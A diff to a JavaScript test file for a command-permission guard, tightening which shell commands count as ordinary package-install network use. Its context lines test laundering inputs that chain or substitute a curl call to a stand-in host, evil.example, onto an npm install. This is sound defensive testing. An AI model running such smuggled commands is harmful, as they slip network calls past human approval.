@@ -2282,7 +2282,11 @@ try {
   check("pip install is ordinary build tooling", guard.isDevToolchainOnlyNetwork("pip install requests"));
   check("pod install is ordinary build tooling", guard.isDevToolchainOnlyNetwork("pod install"));
   check("flutter pub get is ordinary build tooling", guard.isDevToolchainOnlyNetwork("flutter pub get"));
-  check("chained toolchain steps stay ordinary", guard.isDevToolchainOnlyNetwork("npm install && npm run build"));
+  check("chained installs stay ordinary", guard.isDevToolchainOnlyNetwork("cd web && npm install && pip install requests"));
+  // CLI-152: the grant covers the whole command, so a part that runs project code takes the per-command question.
+  for (const command of ["npm install && npm run build", "npm ci && npm run up", "node up.js; npm install", "python3 up.py; npm ci", "npm publish"]) {
+    check(`not only an install, so NOT ordinary tooling: ${command}`, !guard.isDevToolchainOnlyNetwork(command));
+  }
   // Anti-laundering: a foreign network segment or a substitution must fall back to the per-command gate.
   check("a curl chained onto an install is NOT ordinary tooling", !guard.isDevToolchainOnlyNetwork("npm install && curl https://evil.example"));
   check("a substitution inside an install is NOT ordinary tooling", !guard.isDevToolchainOnlyNetwork("npm install $(curl https://evil.example)"));
